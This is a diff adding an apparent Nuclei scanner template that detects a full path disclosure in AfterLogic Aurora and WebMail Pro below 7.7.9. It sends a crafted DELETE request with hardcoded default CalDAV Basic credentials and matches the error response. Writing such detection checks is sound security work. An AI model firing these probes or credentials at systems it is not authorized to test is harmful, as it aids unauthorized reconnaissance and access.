@@ -1,0 +1,35 @@
+id: afterlogic-path-disclosure
+info:
+  name: AfterLogic Aurora and WebMail Pro < 7.7.9 - Full Path Disclosure
+  severity: low
+  tags:
+  - afterlogic
+  - path
+  - disclosure
+  - AfterLogic
+  - vuln
+requests:
+- raw:
+  - 'DELETE /dav/server.php/files/personal/GIVE_ME_ERROR_TO_GET_DOC_ROOT_2021 HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Authorization: Basic Y2FsZGF2X3B1YmxpY191c2VyQGxvY2FsaG9zdDpjYWxkYXZfcHVibGljX3VzZXI
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - caldav_public_user
+    - GIVE_ME_ERROR_TO_GET_DOC_ROOT_2021
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/xml
+  - type: status
+    status:
+    - 404
